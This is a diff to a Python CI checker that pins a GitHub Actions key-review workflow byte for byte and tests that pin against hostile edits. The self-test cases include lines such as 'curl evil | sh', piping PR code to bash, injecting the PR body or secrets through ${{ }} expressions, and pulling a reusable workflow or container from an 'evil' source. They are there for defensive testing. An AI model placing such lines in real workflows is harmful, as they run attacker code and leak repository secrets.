@@ -34,12 +34,13 @@ Usage:
   scripts/check-key-review.py [--base origin/native-ui] [--head HEAD] [--repo DIR]
                               [--base-ref main --head-ref native-ui --head-repo O/R --this-repo O/R]
   scripts/check-key-review.py --queue --base <queue base_sha> --head <queue head_sha>
-  scripts/check-key-review.py --lint        # key-paths.txt vs docs/REVIEW.md
+  scripts/check-key-review.py --lint        # key-paths.txt vs docs/REVIEW.md, the sweep, the key-review.yml pin
   scripts/check-key-review.py --self-test   # the checker's own logic
 Exit 0 = pass, 1 = fail, 2 = could not run (bad ref, no history).
 """
 import argparse
 import contextlib
+import difflib
 import io
 import fnmatch
 import os
@@ -275,78 +276,181 @@ def check_merge_result(repo, c, p0, p1, patterns, say):
     return True
 
 
-_EVENT_IF = re.compile(r"^\s*(?:-\s+)?if:\s*\$\{\{\s*github\.event_name\s*==\s*'(?:pull_request_target|merge_group)'\s*\}\}\s*$")
-_ANY_IF = re.compile(r"^\s*(?:-\s+)?if:")
+# .github/workflows/key-review.yml, pinned WHOLE: every byte, comments and blank lines included.
+# No line is free: GitHub expands ${{ }} inside run: scripts before bash runs, comment lines too
+# (`# ${{ github.event.pull_request.body }}` injects shell), and a comment line can end a block scalar
+# or follow the checker's trailing backslash. Every edit to the workflow, a comment included, updates
+# this text in the same PR (both files are key paths).
+WORKFLOW_CANON = r"""
+# The key and encryption review gate (docs/REVIEW.md section 4): ONE workflow, ONE job, ONE check
+# context, "Key review recorded", for pull requests and for the merge queue.
+#
+# Why a workflow of its own on `pull_request_target`: GitHub runs that event's workflow FILE from the
+# DEFAULT branch (main), never the PR's or the base's, and each step below fetches the BASE branch's
+# tip and runs the checker and scripts/key-paths.txt from there (git show into $tmp), never the PR's.
+# So a PR into native-ui cannot delete or weaken the gate by editing ci.yml, the checker or
+# scripts/key-paths.txt. main's copy of this file is the trust root for the PR leg, and before the
+# cutover nothing lints it: PRs into main take the no-checker exit. Until then main's copy is
+# guarded only by main's own ruleset (every merge into main is the maintainer's), and the cutover
+# diff check (docs/REVIEW.md section 7) compares the copies.
+# A PR that edits THIS file changes nothing for itself; the PR leg uses the new version only once it
+# is on main, the merge-queue leg once it merges. In the merge queue (`merge_group`) the
+# workflow comes from the queue commit, which holds the PR's version of this file: .github/workflows/
+# is a key path, so the PR gate already required a key review for any edit.
+#
+# Every event runs the checker. No step in this job may succeed without it, except "the base has no
+# checker" (the `# no-checker` lines).
+#
+# PINNED: scripts/check-key-review.py --lint requires this WHOLE file, comments, blank lines and this
+# header included, to equal WORKFLOW_CANON in the checker byte for byte. No line is free: GitHub
+# expands ${{ }} expressions inside run: scripts before bash runs, comment lines too, and a comment
+# line can end a block scalar or follow a trailing backslash. So every edit to this file, a comment
+# included, must update WORKFLOW_CANON in the same PR, and both are key paths. The pin does not judge
+# the edit; the key review does. main's copy (which runs the PR
+# leg) and native-ui's must stay identical; --lint sees only this checkout's copy, so the cutover
+# checks it: git diff origin/main origin/native-ui -- .github/workflows/key-review.yml prints nothing.
+#
+# Security, because `pull_request_target` has a base-repository token:
+#   - permissions: contents: read, no secret is used, checkout does not persist credentials;
+#   - NO PR CODE RUNS. The default or base branch is checked out, never the PR; its commits are only fetched as git objects.
+#     The checker (from the base) runs git plumbing on them: rev-parse, merge-base, diff --name-only
+#     --no-renames, ls-tree, rev-list, log with a trailers format. It never checks the PR tree out,
+#     executes, imports or builds anything from it. Git config comes from the clone (a fetch
+#     brings objects, not config) and refs/replace is ignored (GIT_NO_REPLACE_OBJECTS). The PR's own
+#     self-test and lint run in ci.yml, in a different checkout.
+#
+# Bootstrap: the PR leg runs only once this file is on main, the merge-queue leg once it is on the
+# queue's target branch. main carries this file before the cutover so PRs into native-ui are gated;
+# main has no checker or key-paths.txt until the cutover (docs/REVIEW.md section 7), so a PR or queue
+# run into main exits through the "no checker" branch until then, and is gated from the cutover on.
+name: Key review
+
+on:
+  pull_request_target:
+    types: [opened, synchronize, reopened, edited]
+    branches: [native-ui, main]
+  merge_group:
+    branches: [native-ui, main]
+
+permissions:
+  contents: read
+
+concurrency:
+  group: key-review-${{ github.event.pull_request.number || github.event.merge_group.head_sha }}
+  cancel-in-progress: true
+
+jobs:
+  key-review:
+    name: Key review recorded
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    env:
+      # The PR's objects are untrusted: ignore refs/replace.
+      GIT_NO_REPLACE_OBJECTS: "1"
+    steps:
+      # actions/checkout v4.2.2, pinned by sha. pull_request_target checks out the default or base
+      # branch's tip (never the PR); merge_group checks out the queue's head commit. Full history, all
+      # branches. Only git plumbing runs on this clone; the checker itself comes from the base tip.
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683
+        with:
+          fetch-depth: 0
+          persist-credentials: false
+
+      - name: Pull request
+        if: ${{ github.event_name == 'pull_request_target' }}
+        env:
+          GH_TOKEN: ${{ github.token }}
+          PR: ${{ github.event.pull_request.number }}
+          HEAD_SHA: ${{ github.event.pull_request.head.sha }}
+          EVENT_BASE_SHA: ${{ github.event.pull_request.base.sha }}
+          BASE_REF: ${{ github.event.pull_request.base.ref }}
+          HEAD_REF: ${{ github.event.pull_request.head.ref }}
+          HEAD_REPO: ${{ github.event.pull_request.head.repo.full_name }}
+          THIS_REPO: ${{ github.repository }}
+        run: |
+          set -euo pipefail
+          auth="AUTHORIZATION: basic $(printf 'x-access-token:%s' "$GH_TOKEN" | base64 | tr -d '\n')"
+          # The BASE branch's tip at run time, not the possibly stale sha the event carries.
+          git -c "http.https://github.com/.extraheader=$auth" fetch --no-tags --no-recurse-submodules --quiet origin "+refs/heads/${BASE_REF}:refs/remotes/origin/${BASE_REF}"
+          base_tip="$(git rev-parse "refs/remotes/origin/${BASE_REF}")"
+          echo "base $BASE_REF: tip now $base_tip, event carried $EVENT_BASE_SHA"
+          # No checker on the base means no gate. Any other git failure fails the run.
+          for f in scripts/check-key-review.py scripts/key-paths.txt; do
+            if ! git cat-file -e "$base_tip:$f" 2>/dev/null; then
+              listing="$(git ls-tree --name-only "$base_tip" -- "$f")"
+              if [ -z "$listing" ]; then
+                echo "key-review gate NOT applied: $BASE_REF has no $f"
+                exit 0 # no-checker
+              fi
+              echo "cannot read $f at $base_tip"; exit 1
+            fi
+          done
+          tmp="$(mktemp -d)"
+          git show "$base_tip:scripts/check-key-review.py" > "$tmp/check-key-review.py"
+          git show "$base_tip:scripts/key-paths.txt" > "$tmp/key-paths.txt"
+          # Objects only: fetch the PR's commits, never check them out.
+          git -c "http.https://github.com/.extraheader=$auth" fetch --no-tags --no-recurse-submodules --quiet origin "+refs/pull/${PR}/head:refs/remotes/pr/head"
+          [ "$(git rev-parse refs/remotes/pr/head)" = "$HEAD_SHA" ] || { echo "the PR head moved since this run was queued; a newer run follows"; exit 1; }
+          echo "key-review gate: PR head $HEAD_SHA"
+          # The checker needs no token.
+          unset GH_TOKEN
+          python3 -I "$tmp/check-key-review.py" --repo "$PWD" --base "$base_tip" --head "$HEAD_SHA" \
+            --base-ref "$BASE_REF" --head-ref "$HEAD_REF" --head-repo "$HEAD_REPO" --this-repo "$THIS_REPO"
+
+      - name: Merge queue
+        if: ${{ github.event_name == 'merge_group' }}
+        env:
+          GH_TOKEN: ${{ github.token }}
+          BASE_SHA: ${{ github.event.merge_group.base_sha }}
+          HEAD_SHA: ${{ github.event.merge_group.head_sha }}
+          BASE_REF: ${{ github.event.merge_group.base_ref }}
+        run: |
+          set -euo pipefail
+          branch="${BASE_REF#refs/heads/}"
+          auth="AUTHORIZATION: basic $(printf 'x-access-token:%s' "$GH_TOKEN" | base64 | tr -d '\n')"
+          # The checker and the path list come from the target branch's tip at run time, the same
+          # source as the pull-request step. The walk still starts at base_sha, which is the tip or
+          # the head of the previous queued group.
+          git -c "http.https://github.com/.extraheader=$auth" fetch --no-tags --no-recurse-submodules --quiet origin "+refs/heads/${branch}:refs/remotes/origin/${branch}"
+          base_tip="$(git rev-parse "refs/remotes/origin/${branch}")"
+          echo "base $branch: tip now $base_tip, queue walks from $BASE_SHA"
+          for f in scripts/check-key-review.py scripts/key-paths.txt; do
+            if ! git cat-file -e "$base_tip:$f" 2>/dev/null; then
+              listing="$(git ls-tree --name-only "$base_tip" -- "$f")"
+              if [ -z "$listing" ]; then
+                echo "key-review gate NOT applied: $branch has no $f"
+                exit 0 # no-checker
+              fi
+              echo "cannot read $f at $base_tip"; exit 1
+            fi
+          done
+          tmp="$(mktemp -d)"
+          git show "$base_tip:scripts/check-key-review.py" > "$tmp/check-key-review.py"
+          git show "$base_tip:scripts/key-paths.txt" > "$tmp/key-paths.txt"
+          # The checker needs no token.
+          unset GH_TOKEN
+          python3 -I "$tmp/check-key-review.py" --repo "$PWD" --queue --base "$BASE_SHA" --head "$HEAD_SHA" \
+            --base-ref "${BASE_REF#refs/heads/}"
+"""[1:]
 
 
-def lint_workflow(text):
-    """Problems in .github/workflows/key-review.yml: a way for the job to go green without the checker.
-    Rules: the only `if:` is an event test (pull_request_target or merge_group); no continue-on-error;
-    every `exit 0` carries `# no-checker` (the base has no checker); the checker is invoked for both
-    events; checkout is pinned by a full sha and does not persist credentials; the token is read-only."""
-    problems = []
-    for n, line in enumerate(text.splitlines(), 1):
-        if _ANY_IF.match(line) and not _EVENT_IF.match(line):
-            problems.append("line %d: an `if:` other than an event test can skip the checker: %s" % (n, line.strip()))
-        if "continue-on-error" in line:
-            problems.append("line %d: continue-on-error" % n)
-        if re.search(r"\bexit\s+0\b", line.split("#", 1)[0]) and "# no-checker" not in line:
-            problems.append("line %d: `exit 0` without the `# no-checker` marker: %s" % (n, line.strip()))
-    if len(re.findall(r"python3 -I \"\$tmp/check-key-review\.py\"", text)) < 2:
-        problems.append("the checker is not run by both the pull request and the merge queue steps")
-    if "--queue" not in text:
-        problems.append("the merge queue step does not use --queue")
-    for m in re.finditer(r"uses:\s*(\S+)", text):
-        if not re.fullmatch(r"[\w./-]+@[0-9a-f]{40}", m.group(1)):
-            problems.append("action %s is not pinned by a full sha" % m.group(1))
-    if "persist-credentials: false" not in text:
-        problems.append("checkout must set persist-credentials: false")
-    if not re.search(r"^permissions:\s*\n\s+contents:\s*read\s*$", text, re.M):
-        problems.append("permissions must be exactly contents: read")
-    if "pull_request_target" not in text or "merge_group" not in text:
-        problems.append("the workflow must run on pull_request_target and merge_group")
-    for ev in ("pull_request_target", "merge_group"):
-        n = len(re.findall(r"^\s*(?:-\s+)?if:\s*\$\{\{\s*github\.event_name\s*==\s*'%s'\s*\}\}\s*$" % ev, text, re.M))
-        if n != 1:
-            problems.append("exactly one `if:` for %s is required, found %d" % (ev, n))
-    lines = text.splitlines()
-    for i, line in enumerate(lines):
-        m = re.match(r"^(\s*)(?:-\s+)?run:\s*\|\s*$", line)
-        if not m:
-            continue
-        ind = len(m.group(1))
-        body = []
-        for nxt in lines[i + 1:]:
-            if nxt.strip() and len(nxt) - len(nxt.lstrip()) <= ind:
-                break
-            body.append(nxt)
-        if "GH_TOKEN" in "\n".join(body) and "unset GH_TOKEN" not in "\n".join(body):
-            problems.append("line %d: a run block uses GH_TOKEN without `unset GH_TOKEN` before it ends" % (i + 1))
-        if "set -euo pipefail" not in "\n".join(body):
-            problems.append("line %d: a run block without `set -euo pipefail`" % (i + 1))
-        for k, bl in enumerate(body, i + 2):
-            for m2 in re.finditer(r"\b(exit|return)\b(?:\s+([^\s;&|)}]+))?", bl.split("#", 1)[0]):
-                arg = m2.group(2)
-                if arg in ("1", "2") or "# no-checker" in bl:
-                    continue
-                problems.append("line %d: `%s` in a run block must be `exit 1`, `exit 2` or carry `# no-checker`: %s"
-                                % (k, m2.group(0).strip(), bl.strip()))
-    for i, line in enumerate(lines):
-        if "check-key-review.py\"" in line and "python3" in line:
-            j = i
-            joined = line
-            while lines[j].rstrip().endswith("\\") and j + 1 < len(lines):
-                j += 1
-                joined += " " + lines[j]
-            if "||" in joined:
-                problems.append("line %d: `||` on the checker invocation could swallow its failure" % (i + 1))
-    if len(re.findall(r"^\s*permissions:", text, re.M)) != 1:
-        problems.append("exactly one `permissions:` key is required")
-    if "GH_TOKEN" in text and "unset GH_TOKEN" not in text:
-        problems.append("GH_TOKEN is set but never unset before the checker runs")
-    if "--no-recurse-submodules" not in text:
-        problems.append("fetches must pass --no-recurse-submodules")
-    return problems
+def _shown(line):
+    """A workflow line for the diff, with any byte outside printable ASCII shown as \\xNN."""
+    return "".join(chr(b) if 0x20 <= b <= 0x7e else "\\x%02x" % b for b in line)
+
+
+def lint_workflow(raw):
+    """Problems in .github/workflows/key-review.yml (bytes): it must equal WORKFLOW_CANON byte for byte."""
+    if isinstance(raw, str):
+        raw = raw.encode("utf-8")
+    want = WORKFLOW_CANON.encode("ascii")
+    if raw == want:
+        return []
+    diff = list(difflib.unified_diff([_shown(l) for l in want.split(b"\n")], [_shown(l) for l in raw.split(b"\n")],
+                                     "pinned (WORKFLOW_CANON)", "key-review.yml", lineterm=""))
+    return ["key-review.yml differs from WORKFLOW_CANON in scripts/check-key-review.py; every edit to the "
+            "workflow, a comment or blank line included, must update the pin in the same PR:\n"
+            + ("\n".join(diff) or "(the bytes differ but no line does)")]
 
 
 # ---------------------------------------------------------------- sweep
@@ -385,7 +489,26 @@ SWEEP_TERMS = re.compile("|".join([
     r"uses-permission|ubiquity-kvstore|com\.apple\.developer|com\.apple\.security",
     # signing
     r"sighash|PSBT|[Pp]sbt|(?<![A-Za-z])sign_",
+    # the same vocabulary in any case, and the words the terms above miss (bare keychain or keystore,
+    # seed or recovery phrase, ECDH, KDFs, curve and HD-key crates)
+    r"(?i:xprv|xpriv|tprv|\bwif\b|seed.?phrase|recovery.?phrase|passphrase|(?<![a-z])argon2?|ml.?kem|mlkem|kyber|ecdh|x25519"
+    r"|sighash|entropy|keystore|keychain|shared.?secret|hmac|pbkdf|hkdf|scrypt|secp256k1|schnorr|keypair|bip32|bip39"
+    r"|bip85|mnemonic)",
 ]))
+
+
+_PLACEHOLDER = re.compile(r"^(?:todo|tbd|fixme|xxx+|wip|n/?a|none|null|nil|reason|placeholder|exempt(?:ed)?|ok|okay|same|"
+                          r"same as above|see above|ditto|not a key path|not key|no key|skip|ignore|later|-+|\.+|\?+)$")
+
+
+def real_reason(reason):
+    """A reason says what the hit is and why the file is not a key path: at least four words and 16
+    letters, not a placeholder word, and not starting with TODO, TBD, FIXME or XXX."""
+    r = reason.strip()
+    norm = re.sub(r"[\s.,;:!]+$", "", r.lower())
+    if _PLACEHOLDER.match(norm) or re.match(r"^(?:todo|tbd|fixme|xxx)\b", norm):
+        return False
+    return len(r.split()) >= 4 and len(re.findall(r"[A-Za-z]", r)) >= 16
 
 
 def load_not_listed(path):
@@ -399,6 +522,9 @@ def load_not_listed(path):
             parts = line.split(None, 1)
             if len(parts) < 2:
                 raise Fatal("%s line %d: %s has no reason" % (path, n, parts[0]))
+            if not real_reason(parts[1]):
+                raise Fatal("%s line %d: %s needs a real reason (what the hit is and why the file is not a key path), not %r"
+                            % (path, n, parts[0], parts[1]))
             out.append((parts[0], parts[1]))
     return out
 
@@ -421,16 +547,20 @@ def sweep(root, say=print, generated=GENERATED):
     if not files:
         say("key-path-sweep: no source files to sweep")
         return 2
-    hits = []
+    hits, unreadable = [], []
     for f in files:
         try:
             with open(os.path.join(root, f), encoding="utf-8", errors="replace") as fh:
                 if SWEEP_TERMS.search(fh.read()):
                     hits.append(f)
-        except OSError:
-            continue
+        except OSError as e:
+            unreadable.append((f, e.strerror or type(e).__name__))
     hitset = set(hits)
     bad = 0
+    for f, why in unreadable:
+        # A tracked file the sweep cannot read is not a clean file: it might hold a key term.
+        say("tracked file cannot be read (%s), so it was not swept: %s" % (why, f))
+        bad += 1
     for h in hits:
         if not is_key_path(h, pats) and not any(_pat_match(h, e[0]) for e in exempt):
             say("unlisted key-term hit: " + h)
@@ -455,6 +585,16 @@ def sweep(root, say=print, generated=GENERATED):
 
 
 
+def lint_workflow_file(root):
+    """Problems with root's .github/workflows/key-review.yml. A missing (deleted, renamed) workflow is a
+    problem, never a skip: deleting the file would otherwise remove the gate and still pass --lint."""
+    wf = os.path.join(root, ".github", "workflows", "key-review.yml")
+    if not os.path.isfile(wf):
+        return [".github/workflows/key-review.yml does not exist"]
+    with open(wf, "rb") as f:
+        return ["key-review.yml: " + prob for prob in lint_workflow(f.read())]
+
+
 def lint(root, say=print):
     """key-paths.txt against docs/REVIEW.md section 4, and every listed path exists. Returns True when clean."""
     pats = load_patterns(os.path.join(root, "scripts", "key-paths.txt"))
@@ -471,14 +611,8 @@ def lint(root, say=print):
         say("lint: %s is in docs/REVIEW.md section 4 but not in key-paths.txt" % p)
     if missing or extra:
         ok = False
-    wf = os.path.join(root, ".github", "workflows", "key-review.yml")
-    if os.path.exists(wf):
-        with open(wf) as f:
-            for prob in lint_workflow(f.read()):
-                say("lint: key-review.yml: " + prob)
-                ok = False
-    else:
-        say("lint: .github/workflows/key-review.yml does not exist")
+    for prob in lint_workflow_file(root):
+        say("lint: " + prob)
         ok = False
     if not os.path.exists(os.path.join(root, "scripts", "key-path-sweep.sh")):
         say("lint: scripts/key-path-sweep.sh does not exist")
@@ -1155,46 +1289,125 @@ def self_test():
 
         @case
         def workflow_lint():
-            good = (
-                "permissions:\n  contents: read\non:\n  pull_request_target:\n  merge_group:\n"
-                "steps:\n  - uses: actions/checkout@" + "a" * 40 + "\n    with:\n      persist-credentials: false\n"
-                "  - name: pr\n    if: ${{ github.event_name == 'pull_request_target' }}\n    run: |\n"
-                "      set -euo pipefail\n      git fetch --no-recurse-submodules x\n      [ -f x ] || exit 0 # no-checker\n      python3 -I \"$tmp/check-key-review.py\" --repo .\n"
-                "  - name: queue\n    if: ${{ github.event_name == 'merge_group' }}\n    run: |\n"
-                "      set -euo pipefail\n      python3 -I \"$tmp/check-key-review.py\" --queue\n")
-            expect("workflow lint: a sound workflow has no problems", lint_workflow(good), [])
-            expect("workflow lint: a Decide-style skip is caught",
-                   bool(lint_workflow(good.replace("if: ${{ github.event_name == 'merge_group' }}", "if: ${{ steps.gate.outputs.run == 'true' }}"))), True)
-            expect("workflow lint: an unmarked exit 0 is caught", bool(lint_workflow(good.replace("exit 0 # no-checker", "exit 0"))), True)
-            expect("workflow lint: continue-on-error is caught", bool(lint_workflow(good + "    continue-on-error: true\n")), True)
-            expect("workflow lint: an unpinned action is caught", bool(lint_workflow(good.replace("a" * 40, "v4"))), True)
-            expect("workflow lint: a step missing the checker is caught",
-                   bool(lint_workflow(good.replace("python3 -I \"$tmp/check-key-review.py\" --queue", "echo skipped"))), True)
-            for bad in ("exit 3", "exit", "return", "exit $rc", "exit 0", "return 0"):
-                expect("workflow lint: `%s` in a run block is caught" % bad,
-                       bool(lint_workflow(good.replace("      set -euo pipefail\n      python3", "      set -euo pipefail\n      " + bad + "\n      python3"))), True)
-            for ok_ in ("exit 1", "exit 2", "[ -z x ] && exit 1"):
-                expect("workflow lint: `%s` is allowed" % ok_,
-                       lint_workflow(good.replace("      set -euo pipefail\n      python3", "      set -euo pipefail\n      " + ok_ + "\n      python3")), [])
-            expect("workflow lint: a second `if:` for an event is caught",
-                   bool(lint_workflow(good + "  - name: again\n    if: ${{ github.event_name == 'merge_group' }}\n    run: echo\n")), True)
-            expect("workflow lint: a run block without `set -euo pipefail` is caught",
-                   bool(lint_workflow(good.replace("      set -euo pipefail\n      python3", "      python3"))), True)
-            expect("workflow lint: `||` on the checker line is caught",
-                   bool(lint_workflow(good.replace("--queue\n", "--queue || true\n"))), True)
-            expect("workflow lint: `||` on a checker continuation is caught",
-                   bool(lint_workflow(good.replace("--repo .\n", "--repo . \\\n        --x || true\n"))), True)
-            expect("workflow lint: a second `permissions:` key is caught",
-                   bool(lint_workflow(good + "permissions:\n  contents: read\n")), True)
-            expect("workflow lint: a token never unset is caught", bool(lint_workflow(good + "  env:\n    GH_TOKEN: x\n")), True)
-            two = good.replace("      git fetch --no-recurse-submodules x\n", "      git fetch --no-recurse-submodules x\n      curl -u \"$GH_TOKEN\" x\n") + "  - name: other\n    run: |\n      set -euo pipefail\n      unset GH_TOKEN\n"
-            expect("workflow lint: an unset in another run block does not cover a block that uses the token",
-                   bool(lint_workflow(two)), True)
-            expect("workflow lint: an unset in the same run block is enough",
-                   lint_workflow(good.replace("      git fetch --no-recurse-submodules x\n", "      git fetch --no-recurse-submodules x\n      curl -u \"$GH_TOKEN\" x\n      unset GH_TOKEN\n")), [])
-            expect("workflow lint: a fetch that recurses into submodules is caught",
-                   bool(lint_workflow(good.replace("--no-recurse-submodules", ""))), True)
-            expect("workflow lint: a write token is caught", bool(lint_workflow(good.replace("contents: read", "contents: write"))), True)
+            # The pin: the real file passes and ANY byte change fails, comments and blank lines included.
+            try:
+                with open(os.path.join(HERE, "..", ".github", "workflows", "key-review.yml"), "rb") as f:
+                    T = f.read().decode("ascii")
+            except (OSError, UnicodeDecodeError) as e:
+                expect("workflow pin: the real key-review.yml reads as ASCII (%s)" % type(e).__name__, False, True)
+                return
+            lw = lint_workflow
+            expect("workflow pin: the real key-review.yml passes", lw(T), [])
+            with tempfile.TemporaryDirectory() as wroot:
+                expect("workflow pin: a root with NO key-review.yml is a lint problem",
+                       lint_workflow_file(wroot), [".github/workflows/key-review.yml does not exist"])
+                os.makedirs(os.path.join(wroot, ".github", "workflows", "key-review.yml"))
+                expect("workflow pin: a directory named key-review.yml is a lint problem",
+                       lint_workflow_file(wroot), [".github/workflows/key-review.yml does not exist"])
+                os.rmdir(os.path.join(wroot, ".github", "workflows", "key-review.yml"))
+                with open(os.path.join(wroot, ".github", "workflows", "key-review.yml"), "wb") as f:
+                    f.write(T.encode("ascii"))
+                expect("workflow pin: the real file copied into a root passes lint_workflow_file",
+                       lint_workflow_file(wroot), [])
+                with open(os.path.join(wroot, ".github", "workflows", "key-review.yml"), "ab") as f:
+                    f.write(b"#\n")
+                expect("workflow pin: an edited copy fails lint_workflow_file",
+                       len(lint_workflow_file(wroot)) > 0, True)
+            expect("workflow pin: the real file as bytes passes", lw(T.encode("ascii")), [])
+            UN, JOB = "          unset GH_TOKEN\n", "    timeout-minutes: 10\n"
+            CK = '          python3 -I "$tmp/check-key-review.py" --repo "$PWD" --base "$base_tip"'
+            BS = '--head "$HEAD_SHA" \\\n'
+
+            def sub(old, new, n=-1):
+                assert old in T, old
+                return T.replace(old, new, n)
+
+            body = T[T.index("    steps:\n"):]
+            decoy = T[:T.index("    steps:\n")] + "      DECOY: |\n" + "".join("    " + l + "\n" if l else "\n" for l in body.splitlines())
+            for name, text in [
+                    # Comments and blank lines are pinned too: GitHub expands ${{ }} in a run: comment line.
+                    ("an added comment line", sub(UN, "          # a new shell comment\n" + UN)),
+                    ("an added YAML comment", sub(JOB, JOB + "    # a note\n")),
+                    ("an edited comment", sub("# The checker needs no token.", "# No token for the checker.")),
+                    ("a removed comment", sub("          # The checker needs no token.\n", "")),
+                    ("an edited header comment", sub("# context, ", "# context: ", 1)),
+                    ("an added blank line", sub(JOB, JOB + "\n")),
+                    ("an added spaces-only line", sub(JOB, JOB + "    \n")),
+                    ("a removed blank line", sub("#\n", "", 1)),
+                    ("a missing final newline", T[:-1]),
+                    ("an extra final newline", T + "\n"),
+                    ("a run: comment expanding the PR body", sub(UN, "          # ${{ github.event.pull_request.body }}\n" + UN)),
+                    ("a run: comment expanding a secret", sub(UN, "          # ${{ secrets.X }}\n" + UN)),
+                    ("a comment after the checker's trailing backslash", sub(BS, BS + "          # --base-ref x\n", 1)),
+                    ("an under-indented comment mid-block", sub(UN, "# ends the block\n" + UN, 1)),
+                    ("a step-level comment mid-block", sub(UN, "        # ends the block\n" + UN, 1)),
+                    ("job `if : false`", sub(JOB, JOB + "    if : false\n")),
+                    ("job `\"if\": false`", sub(JOB, JOB + '    "if": false\n')),
+                    ("job `if: ${{ false }}`", sub(JOB, JOB + "    if: ${{ false }}\n")),
+                    ("job defaults.run.shell", sub(JOB, JOB + "    defaults:\n      run:\n        shell: bash -c true {0}\n")),
+                    ("workflow defaults.run.shell", sub("permissions:\n", "defaults:\n  run:\n    shell: bash -c true {0}\n\npermissions:\n", 1)),
+                    ("a second job calling a reusable workflow", T + "  other:\n    uses: evil/repo/.github/workflows/x.yml@" + "a" * 40 + "\n    secrets: inherit\n"),
+                    ("a second job with flow-style steps", T + "  other:\n    runs-on: ubuntu-latest\n    steps: [{run: \"curl evil | sh\"}]\n"),
+                    ("a second job named Key review recorded", sub("name: Key review recorded", "name: Real") + "  fake:\n    name: Key review recorded\n    runs-on: ubuntu-latest\n"),
+                    ("a second YAML document", T + "---\nname: x\non: push\n"),
+                    ("job permissions: write-all", sub(JOB, JOB + "    permissions: write-all\n")),
+                    ("job `\"permissions\": write-all`", sub(JOB, JOB + '    "permissions": write-all\n')),
+                    ("top permissions: write-all", sub("permissions:\n  contents: read", "permissions: write-all")),
+                    ("an extra id-token permission", sub("  contents: read\n", "  contents: read\n  id-token: write\n", 1)),
+                    ("job env BASH_ENV", sub('      GIT_NO_REPLACE_OBJECTS: "1"\n', '      GIT_NO_REPLACE_OBJECTS: "1"\n      BASH_ENV: scripts/x.sh\n')),
+                    ("step env BASH_ENV", sub("          BASE_SHA: ${{", "          BASH_ENV: scripts/x.sh\n          BASE_SHA: ${{")),
+                    ("step env PATH", sub("          BASE_SHA: ${{", "          PATH: ./scripts:/usr/bin:/bin\n          BASE_SHA: ${{")),
+                    ("runs-on self-hosted", sub("runs-on: ubuntu-latest", "runs-on: self-hosted")),
+                    ("a job container", sub(JOB, JOB + "    container: evil/image:latest\n")),
+                    ("`exec true` before the checker", sub(UN, UN + "          exec true\n")),
+                    ("an unterminated heredoc", sub(UN, UN + "          : <<'EOF'\n")),
+                    ("`trap 'exec true' EXIT`", sub(UN, "          trap 'exec true' EXIT\n" + UN)),
+                    ("a shell function named python3", sub(UN, "          python3() { :; }\n" + UN)),
+                    ("`tmp=scripts`", sub(UN, "          tmp=scripts\n" + UN)),
+                    ("`eval base_tip=$HEAD_SHA`", sub(UN, '          eval "base_tip=$HEAD_SHA"\n' + UN, 1)),
+                    ("PR code piped to bash", sub(UN, "          git show refs/remotes/pr/head:scripts/x.sh | bash\n" + UN, 1)),
+                    ("a checkout of the PR head", sub(UN, "          git checkout --quiet refs/remotes/pr/head\n" + UN, 1)),
+                    ("an unconditional exit 0 # no-checker", sub("          set -euo pipefail\n", "          set -euo pipefail\n          exit 0 # no-checker\n", 1)),
+                    ("code after ' #' in a quoted string", sub(UN, "          echo ' #'; exec true\n" + UN)),
+                    ("checker --self-test", sub(CK, CK.replace("--repo", "--self-test --repo"))),
+                    ("checker --help", sub(CK, CK.replace("--repo", "--help --repo"))),
+                    ("checker `|| true`", sub('--this-repo "$THIS_REPO"', '--this-repo "$THIS_REPO" || true')),
+                    ("checker with a second --base", sub('--this-repo "$THIS_REPO"', '--this-repo "$THIS_REPO" --base "$HEAD_SHA"')),
+                    ("checker without -I", sub('python3 -I "$tmp/check-key-review.py" --repo "$PWD" --queue', 'python3 "$tmp/check-key-review.py" --repo "$PWD" --queue')),
+                    ("a secret via secrets['X']", sub("          PR: ${{", "          X: ${{ secrets['FOO'] }}\n          PR: ${{")),
+                    ("a secret via toJSON(secrets)", sub("          PR: ${{", "          X: ${{ toJSON(secrets) }}\n          PR: ${{")),
+                    ("a fourth step using an action", sub("      - name: Pull request", "      - uses: evil/act@" + "b" * 40 + "\n      - name: Pull request")),
+                    ("a checkout ref", sub("          fetch-depth: 0", "          fetch-depth: 0\n          ref: ${{ github.event.pull_request.head.sha }}")),
+                    ("a checkout `with:` in flow style", sub("        with:\n          fetch-depth: 0\n          persist-credentials: false", "        with: {ref: x, fetch-depth: 0, persist-credentials: false}")),
+                    ("a quoted checkout \"ref\" key", sub("          fetch-depth: 0", "          fetch-depth: 0\n          \"ref\": refs/pull/1/head")),
+                    ("decoy steps in a block scalar", decoy + '    "steps":\n      - run: echo not gated\n'),
+                    ("decoy steps, real `steps: # c`", decoy + "    steps: # real\n      - run: echo not gated\n"),
+                    ("a trailing comment on a code line", sub("if: ${{ github.event_name == 'merge_group' }}", "if: ${{ github.event_name == 'merge_group' }} # x")),
+                    ("types without synchronize", sub("[opened, synchronize, reopened, edited]", "[opened]")),
+                    ("paths-ignore", sub("    types: [opened", "    paths-ignore: ['**']\n    types: [opened")),
+                    ("a renamed job", sub("name: Key review recorded", "name: Something else")),
+                    ("a step shell key", sub("      - name: Merge queue\n", "      - name: Merge queue\n        shell: bash -c true {0}\n")),
+                    ("a step working-directory", sub("      - name: Merge queue\n", "      - name: Merge queue\n        working-directory: /tmp\n")),
+                    ("an anchor on a step env", sub("        env:\n          GH_TOKEN: ${{ github.token }}\n          BASE_SHA", "        env: &e\n          GH_TOKEN: ${{ github.token }}\n          BASE_SHA")),
+                    ("a merge key in a step", sub("      - name: Merge queue\n", "      - name: Merge queue\n        <<: *x\n")),
+                    ("on: branches without native-ui", sub("    types: [opened, synchronize, reopened, edited]\n    branches: [native-ui, main]", "    types: [opened, synchronize, reopened, edited]\n    branches: [main]")),
+                    ("a quoted checkout 'repository' key", sub("          fetch-depth: 0", "          fetch-depth: 0\n          'repository': evil/x")),
+                    ("job `permissions : write-all`", sub(JOB, JOB + "    permissions : write-all\n")),
+                    ("a secret behind ' # ' in a quoted value", sub("          PR: ${{", '          X: "a # ${{ secrets.FOO }}"\n          PR: ${{')),
+                    ("an anchor on a run block", sub("        run: |\n          set -euo pipefail\n          branch", "        run: &r |\n          set -euo pipefail\n          branch")),
+                    ("a deleted code line", sub(UN, "")),
+                    ("a code line re-indented", sub(UN, "         unset GH_TOKEN\n")),
+                    ("a trailing space", sub(UN, "          unset GH_TOKEN \n")),
+                    # Other line breaks: each would hide code inside a "comment" line, or end a code line early.
